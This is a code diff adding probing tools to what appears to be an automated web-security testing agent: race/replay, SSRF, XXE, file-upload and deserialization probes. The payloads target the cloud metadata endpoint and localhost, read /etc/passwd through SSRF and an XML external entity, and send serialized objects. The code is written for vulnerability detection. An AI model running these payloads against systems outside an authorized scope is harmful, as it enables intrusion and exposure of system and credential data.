@@ -2,7 +2,10 @@
 
 from __future__ import annotations
 
+import hashlib
 import json
+import threading
+from concurrent.futures import ThreadPoolExecutor
 from typing import Any
 from urllib.parse import parse_qsl, urlencode, urlsplit, urlunsplit
 
@@ -27,10 +30,16 @@ def _set_query(url: str, name: str, value: str) -> str:
     return urlunsplit((parts.scheme, parts.netloc, parts.path, urlencode(query), parts.fragment))
 
 
-def _fetch(ctx: ToolContext, url: str, method: str, body: Any = None) -> tuple[str, dict[str, Any]]:
+def _fetch(
+    ctx: ToolContext,
+    url: str,
+    method: str,
+    body: Any = None,
+    headers: dict[str, str] | None = None,
+) -> tuple[str, dict[str, Any]]:
     result = ctx.registry.execute(
         "http_request",
-        {"url": url, "method": method, "body": body, "timeout": 20},
+        {"url": url, "method": method, "headers": headers or {}, "body": body, "timeout": 20},
         ctx,
     )
     if result.is_error:
@@ -127,6 +136,193 @@ def build_active_tools() -> list[ToolSpec]:
             )
         )
 
+    def state_probe(ctx: ToolContext, args: dict[str, Any]) -> ToolResult:
+        url = str(args.get("url") or "").strip()
+        if not url:
+            return ToolResult("url is required", is_error=True)
+        method = str(args.get("method") or "POST").upper()
+        if method not in {"POST", "PUT", "PATCH", "DELETE"}:
+            return ToolResult("state_probe requires a state-changing method", is_error=True)
+        body = args.get("body") or {}
+        replays = min(max(int(args.get("replays") or 2), 1), 6)
+        concurrent = min(max(int(args.get("concurrent") or 2), 1), 8)
+        baseline_error, baseline = _fetch(ctx, url, method, body)
+        if baseline_error:
+            return ToolResult(f"baseline failed: {baseline_error}", is_error=True)
+
+        def attempt() -> dict[str, Any]:
+            error, data = _fetch(ctx, url, method, body)
+            return {"error": error[:200] if error else "", "status": data.get("status"), "length": data.get("body_bytes"), "evidence_id": data.get("evidence_id"), "body_hash": hashlib.sha256(str(data.get("body_preview") or "").encode()).hexdigest()[:12]}
+
+        sequential = [attempt() for _ in range(replays)]
+        barrier = threading.Barrier(concurrent + 1)
+
+        def parallel_attempt() -> dict[str, Any]:
+            barrier.wait()
+            return attempt()
+
+        with ThreadPoolExecutor(max_workers=concurrent) as pool:
+            futures = [pool.submit(parallel_attempt) for _ in range(concurrent)]
+            barrier.wait()
+            parallel = [future.result() for future in futures]
+        all_results = sequential + parallel
+        fingerprints = {(item.get("status"), item.get("length"), item.get("body_hash")) for item in all_results}
+        return ToolResult(
+            json_dumps(
+                {
+                    "url": url,
+                    "method": method,
+                    "baseline_status": baseline.get("status"),
+                    "sequential": sequential,
+                    "parallel": parallel,
+                    "distinct_outcomes": len(fingerprints),
+                    "differential": len(fingerprints) > 1,
+                    "evidence_ids": [item.get("evidence_id") for item in all_results if item.get("evidence_id")],
+                }
+            )
+        )
+
+    def ssrf_probe(ctx: ToolContext, args: dict[str, Any]) -> ToolResult:
+        url = str(args.get("url") or "").strip()
+        parameter = str(args.get("parameter") or "").strip()
+        if not url or not parameter:
+            return ToolResult("url and parameter are required", is_error=True)
+        location = str(args.get("location") or "query").lower()
+        method = str(args.get("method") or ("GET" if location == "query" else "POST")).upper()
+        candidates = [
+            "http://127.0.0.1:80/",
+            "http://169.254.169.254/latest/meta-data/",
+            "http://[::1]:80/",
+            "file:///etc/passwd",
+        ][:6]
+        baseline_url = _set_query(url, parameter, "redloop-baseline") if location == "query" else url
+        baseline_body = {parameter: "redloop-baseline"} if location == "body" else None
+        error, baseline = _fetch(ctx, baseline_url, method, baseline_body)
+        if error:
+            return ToolResult(f"baseline failed: {error}", is_error=True)
+        base_status = baseline.get("status")
+        base_length = int(baseline.get("body_bytes") or 0)
+        results = []
+        for candidate in candidates:
+            target_url = _set_query(url, parameter, candidate) if location == "query" else url
+            body = {parameter: candidate} if location == "body" else None
+            error, data = _fetch(ctx, target_url, method, body)
+            if error:
+                results.append({"candidate": candidate, "error": error[:200]})
+                continue
+            response_body = str(data.get("body_preview") or "")
+            markers = [
+                marker
+                for marker in ("root:x:", "127.0.0.1", "metadata", "No such file", "connection refused", "ECONNREFUSED")
+                if marker.lower() in response_body.lower()
+            ]
+            results.append(
+                {
+                    "candidate": candidate,
+                    "status": data.get("status"),
+                    "status_changed": data.get("status") != base_status,
+                    "length_delta": int(data.get("body_bytes") or 0) - base_length,
+                    "markers": markers,
+                    "evidence_id": data.get("evidence_id"),
+                }
+            )
+        return ToolResult(
+            json_dumps(
+                {
+                    "url": url,
+                    "parameter": parameter,
+                    "location": location,
+                    "results": results,
+                    "differential": any(item.get("markers") or item.get("status_changed") for item in results),
+                }
+            )
+        )
+
+    def xxe_probe(ctx: ToolContext, args: dict[str, Any]) -> ToolResult:
+        url = str(args.get("url") or "").strip()
+        if not url:
+            return ToolResult("url is required", is_error=True)
+        payload = (
+            '<?xml version="1.0" encoding="UTF-8"?>'
+            '<!DOCTYPE redloop [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+            "<redloop>&xxe;</redloop>"
+        )
+        error, data = _fetch(ctx, url, "POST", payload, {"Content-Type": "application/xml"})
+        if error:
+            return ToolResult(f"XXE probe failed: {error}", is_error=True)
+        response_body = str(data.get("body_preview") or "")
+        markers = [marker for marker in ("root:x:", "No such file", "DOCTYPE", "entity", "SAXParseException") if marker.lower() in response_body.lower()]
+        return ToolResult(
+            json_dumps(
+                {
+                    "url": url,
+                    "status": data.get("status"),
+                    "markers": markers,
+                    "differential": bool(markers),
+                    "evidence_id": data.get("evidence_id"),
+                }
+            )
+        )
+
+    def upload_probe(ctx: ToolContext, args: dict[str, Any]) -> ToolResult:
+        url = str(args.get("url") or "").strip()
+        if not url:
+            return ToolResult("url is required", is_error=True)
+        field = str(args.get("field") or "file")
+        filename = str(args.get("filename") or "redloop_probe.svg")
+        content = str(args.get("content") or '<svg xmlns="http://www.w3.org/2000/svg"><text>redloop</text></svg>')
+        boundary = "----redloopboundary7f3a"
+        body = (
+            f"--{boundary}\r\nContent-Disposition: form-data; name=\"{field}\"; filename=\"{filename}\"\r\n"
+            f"Content-Type: image/svg+xml\r\n\r\n{content}\r\n--{boundary}--\r\n"
+        )
+        error, data = _fetch(ctx, url, "POST", body, {"Content-Type": f"multipart/form-data; boundary={boundary}"})
+        if error:
+            return ToolResult(f"upload probe failed: {error}", is_error=True)
+        response_body = str(data.get("body_preview") or "")
+        accepted = data.get("status") in {200, 201, 202} and (filename in response_body or "url" in response_body.lower())
+        return ToolResult(
+            json_dumps(
+                {
+                    "url": url,
+                    "filename": filename,
+                    "status": data.get("status"),
+                    "accepted": accepted,
+                    "response_preview": response_body[:500],
+                    "evidence_id": data.get("evidence_id"),
+                    "differential": accepted,
+                }
+            )
+        )
+
+    def deserialization_probe(ctx: ToolContext, args: dict[str, Any]) -> ToolResult:
+        url = str(args.get("url") or "").strip()
+        if not url:
+            return ToolResult("url is required", is_error=True)
+        payloads = {
+            "php": ('application/x-www-form-urlencoded', 'O:8:"stdClass":0:{}'),
+            "python-pickle": ("application/octet-stream", "gASVHgAAAAAAAACMB2V4cGxvaXSUjAZzeXN0ZW2Uk5Qu"),
+            "java": ("application/x-java-serialized-object", "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA=="),
+        }
+        results = []
+        for name, (content_type, payload) in payloads.items():
+            error, data = _fetch(ctx, url, "POST", payload, {"Content-Type": content_type})
+            if error:
+                results.append({"kind": name, "error": error[:200]})
+                continue
+            body = str(data.get("body_preview") or "")
+            markers = [marker for marker in ("exception", "stack trace", "deserial", "ClassNotFound", "unserialize", "pickle", "InvalidClass") if marker.lower() in body.lower()]
+            results.append({"kind": name, "status": data.get("status"), "markers": markers, "evidence_id": data.get("evidence_id")})
+        return ToolResult(
+            json_dumps(
+                {
+                    "url": url,
+                    "results": results,
+                    "differential": any(item.get("markers") for item in results),
+                }
+            )
+        )
+
     return [
         ToolSpec(
             name="input_probe",
@@ -158,6 +354,77 @@ def build_active_tools() -> list[ToolSpec]:
                 "required": ["url"],
             },
             handler=mass_assignment_probe,
+            action="http",
+        ),
+        ToolSpec(
+            name="state_probe",
+            description="Replay and race a state-changing request to test idempotency and simultaneous state transitions; returns evidence and distinct outcomes.",
+            parameters={
+                "type": "object",
+                "properties": {
+                    "url": {"type": "string"},
+                    "method": {"type": "string", "enum": ["POST", "PUT", "PATCH", "DELETE"]},
+                    "body": {},
+                    "replays": {"type": "integer"},
+                    "concurrent": {"type": "integer"},
+                },
+                "required": ["url", "method"],
+            },
+            handler=state_probe,
+            action="http",
+        ),
+        ToolSpec(
+            name="ssrf_probe",
+            description="Send localhost/metadata/file URL candidates to one parameter and report response differentials and markers.",
+            parameters={
+                "type": "object",
+                "properties": {
+                    "url": {"type": "string"},
+                    "parameter": {"type": "string"},
+                    "location": {"type": "string", "enum": ["query", "body"]},
+                    "method": {"type": "string", "enum": ["GET", "POST", "PUT", "PATCH"]},
+                },
+                "required": ["url", "parameter"],
+            },
+            handler=ssrf_probe,
+            action="http",
+        ),
+        ToolSpec(
+            name="xxe_probe",
+            description="Send an XML external-entity marker to an in-scope parser and report entity/file evidence.",
+            parameters={
+                "type": "object",
+                "properties": {"url": {"type": "string"}},
+                "required": ["url"],
+            },
+            handler=xxe_probe,
+            action="http",
+        ),
+        ToolSpec(
+            name="upload_probe",
+            description="Upload a benign SVG/HTML marker and report whether the endpoint accepts and exposes a stored file.",
+            parameters={
+                "type": "object",
+                "properties": {
+                    "url": {"type": "string"},
+                    "field": {"type": "string"},
+                    "filename": {"type": "string"},
+                    "content": {"type": "string"},
+                },
+                "required": ["url"],
+            },
+            handler=upload_probe,
+            action="http",
+        ),
+        ToolSpec(
+            name="deserialization_probe",
+            description="Send language-specific serialized markers and report parser/error evidence without executing a gadget chain.",
+            parameters={
+                "type": "object",
+                "properties": {"url": {"type": "string"}},
+                "required": ["url"],
+            },
+            handler=deserialization_probe,
             action="http",
         ),
     ]
